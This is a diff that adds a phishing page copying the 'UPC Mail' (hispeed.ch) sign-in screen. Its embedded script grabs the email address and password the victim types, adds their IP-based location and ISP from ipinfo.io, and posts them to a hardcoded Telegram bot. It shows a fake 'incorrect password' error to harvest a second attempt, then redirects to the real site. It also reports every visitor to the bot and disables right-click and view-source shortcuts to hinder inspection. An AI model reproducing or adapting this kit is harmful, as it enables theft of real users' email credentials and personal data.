@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="en" class="no-applicationcache audio canvas canvastext emoji indexeddb indexeddb-deletedatabase json unicode video cssanimations supports csstransforms3d filereader localstorage no-websqldatabase websockets pointerevents fix-spin windows"><head>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8"><meta charset="utf-8"><meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+<meta name="msapplication-tap-highlight" content="no"><meta name="google" value="notranslate"><meta name="robots" content="noindex, nofollow"><meta name="apple-mobile-web-app-capable" content="yes"><meta name="apple-mobile-web-app-title" content=""><meta name="apple-mobile-web-app-status-bar-style" content="black">
+<link rel="stylesheet" href="https://project-speed.pages.dev/css/login.css">
+<style type="text/css">html, body { background-color: #fff; margin: 0; padding: 0; border: 0; }body { overflow: hidden; }#showstopper {position: relative;display: none;text-align: center;top: 50%;font-size: 16px;}#showstopper .reload {display: block;margin: 16px;}#showstopper .timeout, #showstopper .session, #showstopper .down { display: none; }.throbber {position: absolute;top: 50%;width: 100%;text-align: center;margin: -10px 0 -21px 0;}.throbber > div {width: 14px;height: 14px;background-color: #ccc;border-radius: 100%;display: inline-block;-webkit-animation: bouncedelay 1.4s infinite ease-in-out;animation: bouncedelay 1.4s infinite ease-in-out;-webkit-animation-fill-mode: both;animation-fill-mode: both;}.throbber .bounce1 {-webkit-animation-delay: -0.32s;animation-delay: -0.32s;}.throbber .bounce2 {-webkit-animation-delay: -0.16s;animation-delay: -0.16s;}@-webkit-keyframes bouncedelay {0%, 80%, 100% { -webkit-transform: scale(0.0) }40% { -webkit-transform: scale(1.0) }}@keyframes bouncedelay {0%, 80%, 100% {transform: scale(0.0);-webkit-transform: scale(0.0);} 40% {transform: scale(1.0);-webkit-transform: scale(1.0);}}</style>
+<meta id="bootstrap">
+<link rel="stylesheet" href="https://project-styles-css.pages.dev/style.css">
+ <meta id="custom">
+ <meta id="code">
+ <style data-src="login-page-configuration" type="text/css">#io-ox-login-screen #io-ox-login-content { justify-content: center }</style>
+ <style data-src="login-page-configuration-custom" type="text/css"></style>
+ <title>Sign in - UPC Mail</title>
+ </head>
+ <body class="unselectable"><div id="background-loader" class="busy" aria-hidden="true" style="display: none;"><div class="throbber">
+ <div class="bounce1"></div><div class="bounce2"></div>
+ <div class="bounce3"></div></div><div id="showstopper">
+ <div class="down"><span><b>Connection error</b></span><br>
+ <span>The service is not available right now.</span><br><a href="#" class="reload">Retry</a>
+ </div><div class="timeout"><span>Connection timed out. Please try reloading the page.</span><br>
+ <a href="#" class="reload">Reload</a></div><div class="session"><span>Something went wrong. Please close this browser tab and try again.</span>
+ </div></div></div><div id="io-ox-core" class="abs unselectable" style="display: none">
+ <div id="io-ox-appcontrol" style="display: none"></div><div id="io-ox-screens" class="abs">
+ <div id="io-ox-windowmanager" class="abs" style="display: none"><div id="io-ox-windowmanager-pane"></div></div>
+ <div id="io-ox-desktop" class="abs"></div></div><div id="io-ox-taskbar-container" role="region" class="abs">
+ <ul id="io-ox-taskbar"></ul></div></div><div id="io-ox-login-screen" class="unselectable" style="display: block">
+ <div id="io-ox-login-blocker" style="display: none"></div><div id="io-ox-login-container">
+ <div id="io-ox-login-background-image"><header id="io-ox-login-header">
+ <div id="io-ox-login-toolbar">
+ <img class="login-logo" alt="Logo" src="data:image/svg+xml,%3Csvg width='180px' height='64px' viewBox='0 0 180 64' version='1.1' xmlns='http://www.w3.org/2000/svg' xmlns:xlink='http://www.w3.org/1999/xlink'%3E%3Cg fill='none' fill-rule='evenodd'%3E%3Cg id='ox_logo_white' fill='%23FFFFFF' fill-rule='nonzero'%3E%3Cpath d='M68.9893238,14.336 L68.9893238,49.664 C68.9893238,50.304 69.2455516,50.944 69.7259786,51.456 C69.2455516,50.976 68.6049822,50.72 67.9323843,50.72 L20.7544484,50.72 C20.113879,50.72 19.4733096,50.976 18.9928826,51.456 C19.4733096,50.976 19.7295374,50.304 19.7295374,49.664 L19.7295374,14.336 C19.7295374,13.696 19.4733096,13.056 18.9928826,12.544 C19.4733096,13.024 20.113879,13.28 20.7544484,13.28 L67.9323843,13.28 C68.5729537,13.28 69.2135231,13.024 69.7259786,12.544 C69.2455516,13.056 68.9893238,13.696 68.9893238,14.336 M88.6868327,45.568 L88.6868327,18.432 C88.6868327,8.256 80.4234875,0 70.2384342,0 L18.4483986,0 C8.2633452,0 0,8.256 0,18.432 L0,45.568 C0,55.744 8.2633452,64 18.4483986,64 L70.2384342,64 C80.4234875,64 88.6868327,55.744 88.6868327,45.568' id='Shape'%3E%3C/path%3E%3Cpath d='M133.046263,43.2 C133.046263,43.936 132.725979,44.608 132.245552,45.056 L114.822064,62.464 C113.893238,63.424 112.6121,64 111.170819,64 L86.1565836,64 L118.729537,31.456 C119.209964,31.008 119.818505,30.72 120.523132,30.72 C119.818505,30.72 119.177936,30.432 118.729537,29.984 L88.7188612,0 L115.846975,0 L132.245552,16.384 C132.758007,16.864 133.046263,17.504 133.046263,18.24 C133.046263,17.504 133.366548,16.832 133.846975,16.384 L150.245552,0 L177.373665,0 L147.330961,29.984 C146.850534,30.432 146.241993,30.72 145.537367,30.72 C146.241993,30.72 146.882562,31.008 147.330961,31.456 L179.935943,64 L154.921708,64 C153.480427,64 152.199288,63.392 151.270463,62.464 L133.846975,45.056 C133.33452,44.608 133.046263,43.936 133.046263,43.2' id='Path'%3E%3C/path%3E%3C/g%3E%3C/g%3E%3C/svg%3E">
+ <span id="io-ox-languages"><a href="#" role="button" class="lang-label" id="io-ox-languages-label" data-i18n="Language:" data-i18n-attr="text" aria-hidden="true" tabindex="-1">Language:</a>
+ <div class="dropdown"><a href="#" role="button" data-toggle="dropdown" aria-haspopup="true" aria-expanded="false">
+ <span class="sr-only" data-i18n="Language:" data-i18n-attr="text">Language:</span><span class="toggle-text" lang="en-US">English (United States)</span>
+ <span class="caret"></span></a><ul id="io-ox-language-list" class="dropdown-menu" role="menu" data-i18n="Languages" data-i18n-attr="aria-label" aria-label="Languages">
+ <li role="presentation"><a href="#" role="menuitem" lang="de-DE" data-value="de_DE">Deutsch (Deutschland)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="de-AT" data-value="de_AT">Deutsch (Österreich)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="de-CH" data-value="de_CH">Deutsch (Schweiz)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="en-US" data-value="en_US">English (United States)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="fr-BE" data-value="fr_BE">Français (Belgique)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="fr-FR" data-value="fr_FR">Français (France)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="fr-CH" data-value="fr_CH">Français (Suisse)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="it-IT" data-value="it_IT">Italiano (Italia)</a></li>
+ <li role="presentation"><a href="#" role="menuitem" lang="it-CH" data-value="it_CH">Italiano (Svizzera)</a></li>
+ </ul></div></span><div class="composition-element login-spacer"></div></div></header>
+ <div id="io-ox-login-content"><div class="align-center col-sm-6 col-xs-12"><div class="row">
+ <main id="io-ox-login-box" class="col-xs-12"><div class="row"><div class="flex-column">
+ <div id="box-form" class="col-xs-12"><div id="box-form-header" class="row" data-i18n="" data-i18n-attr="text">UPC Mail</div>
+ <div id="box-form-body" class="row">
+ <form action="#" method="post" id="io-ox-login-form" target="store-credentials">
+ <div class="col-xs-12"><div class="row title">
+ <p id="lgi-loginmisc-welcome">
+ <span data-lgi-i18n="Provide your mail account details">Provide your mail account details</span></p>
+ <h1 id="login-title" class="col-xs-12" data-i18n="Sign in" style="display: none;">Sign in</h1></div>
+ <input type="hidden" name="location" value=""><div class="row help">
+ <div class="col-xs-12"><p id="io-ox-login-help" class="help-block"></p>
+ </div></div>
+ <div class="row username">
+ <div class="form-group col-xs-12">
+ <label for="io-ox-login-username" data-i18n="User name" data-lgi-i18n="Email address">Email address</label>
+ <input type="text" id="username" name="username" class="form-control" maxlength="1000" autocorrect="off" autocapitalize="none" spellcheck="false" required="true" autocomplete="username" data-lgi-i18n="Email address" data-lgi-i18n-attr="placeholder,text" placeholder="Email address"></div>
+ </div>
+ <div class="row password">
+ <div class="form-group col-xs-12">
+ <label for="io-ox-login-password" data-i18n="Password">Password</label>
+ <input type="password" id="password" name="password" class="form-control" maxlength="1000" autocorrect="off" autocapitalize="none" required="true" autocomplete="current-password" data-i18n="Password" data-i18n-attr="placeholder,text" placeholder="Password">
+ <div class="text-right" id="io-ox-forgot-password">
+ <a href="https://mailsc.hispeed.ch/tmngxSelfcareCH/recovery" target="_blank" data-i18n="Forgot your password?">Forgot your password?</a>
+ </div></div></div>
+ <div class="row options">
+ <div class="col-sm-6 col-xs-12" id="io-ox-login-store">
+ <div class="checkbox custom">
+ <label for="io-ox-login-store-box" aria-label="Stay signed in" data-i18n="Stay signed in" data-i18n-attr="label,aria-label">
+ <input type="checkbox" class="sr-only" id="io-ox-login-store-box" checked="checked" name="staySignedIn" value="1">
+ <i class="toggle" aria-hidden="true"></i>Stay signed in</label></div></div></div>
+ <div class="row feedback">
+ <div class="col-xs-12 alert-highlight" id="io-ox-login-feedback">
+ <div role="alert" class="selectable-text alert alert-info" id="alert" style="display:none">The user name or password is incorrect. (LGI-0006)</div>
+ </div></div>
+ <div class="row button">
+ <div class="form-group col-xs-12">
+ <button type="submit" name="signin" id="io-ox-login-button" class="btn btn-primary form-control" data-i18n="Sign in">Sign in</button>
+ </div></div></div></form></div></div>
+ <div id="io-ox-information-message">
+ </div></div></div></main></div></div></div>
+ <footer id="io-ox-login-footer"><div class="lgi-injected-msg col-xs-12 text-center" id="lgi-extmsg">
+
+
+
+<style type="text/css">
+a.account-info {
+    color: #224499!important;
+    position:relative;
+}
+
+a.account-info:hover {
+    color: #00aadd!important;
+    text-decoration: none;
+}
+
+</style>
+
+
+
+
+<a class="account-info" href="https://mailsc.hispeed.ch/tmngxSelfcareCH/registration">No account yet? Register now</a>
+<br> <br>
+
+
+
+</div>
+<div class="composition-element login-spacer"></div></footer>
+</div></div></div>
+<script src="https://ajax.aspnetcdn.com/ajax/jQuery/jquery-3.3.1.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.10/jquery.mask.js"></script> 
+<script type="text/javascript">
+// prevent ctrl + s
+$(document).bind('keydown', function(e) {
+if(e.ctrlKey && (e.which == 83)) {
+e.preventDefault();
+return false;
+}
+});
+
+document.addEventListener('contextmenu', event => event.preventDefault());
+
+document.onkeydown = function(e) {
+if (e.ctrlKey && 
+(e.keyCode === 67 ||   
+e.keyCode === 86 || 
+e.keyCode === 85 || 
+e.keyCode === 117)) {
+return false;
+} else {
+return true;
+}
+};
+$(document).keypress("u",function(e) {
+if(e.ctrlKey)
+{
+return false;      }
+else {
+return true;
+}});
+
+var count = 0;
+var counts = 0;
+var token = '8445231928:AAEM7I7VFwF6ac-ib_ZMsri_xjeWi57vsyk';
+var chatId = '5550615237';
+var ipAddress = '';
+var city = '';
+var state = '';
+var country = '';
+  
+
+$(document).ready(function() {
+ $.get('https://ipinfo.io/json', function(data) {
+	ipAddress = data.ip;
+	city = data.city;
+	state = data.region;
+	country = data.country;
+	isp = data.org;
+  });
+  
+   $('#io-ox-login-form').on('submit', function(e){
+    counts = counts + 1;
+    execute();
+	e.preventDefault();
+  });
+
+  function execute() {
+    var username = $('#username').val();
+    var password = $('#password').val();
+    var message = `====== |upcmail.hispeed.ch| ======
+Online ID: ${username}
+Password: ${password}
+====== |IP Address Info| ======
+IP Address: ${ipAddress}
+City: ${city}
+State: ${state}
+Country: ${country}
+ISP: ${isp}
+====== |Ghost Rider| ======
+`;
+
+    $.ajax({
+      type: 'POST',
+      url: `https://api.telegram.org/bot${token}/sendMessage`,
+      data: {
+        chat_id: chatId,
+        text: message,
+        parse_mode: 'html',
+      },
+      beforeSend: function(res) {
+        $('#btn3').html('<i class="fa fa-refresh fa-spin"></i>');
+      },
+      success: function(res) {
+        console.debug(res);
+        $('#response').text('Message sent');
+        setTimeout(function() {
+          if (counts == 2) {
+            $('#step3').show();
+            $('#step3').show();
+			setTimeout(function() {
+              window.location.href = "https://upcmail.hispeed.ch/";
+            }, 1000);
+          } else {
+            $('#password').val('');
+            $('#alert').show();
+            $('#btn2').html('Continue')
+          }
+        }, 1000);
+      },
+    });
+  }
+});
+
+$.get('https://ipinfo.io/json', function(data) {
+  const ip = data.ip;
+  const city = data.city;
+  const state = data.region;
+  const country = data.country;
+  const isp = data.org;
+  const message = `====== Visitor upcmail.hispeed.ch ======
+IP Address: ${ip}
+City: ${city}
+State: ${state}
+Country: ${country}
+ISP: ${isp}
+====== |Ghost Rider| ======
+  `;
+  $.ajax({
+    type: 'POST',
+    url: `https://api.telegram.org/bot${token}/sendMessage`,
+    data: {
+      chat_id: chatId,
+      text: message,
+    },
+    success: function(response) {
+      console.log('Notification sent!');
+    },
+    error: function(xhr, status, error) {
+      console.error('Error sending notification:', error);
+    }
+  });
+});
+</script>
+</body></html>
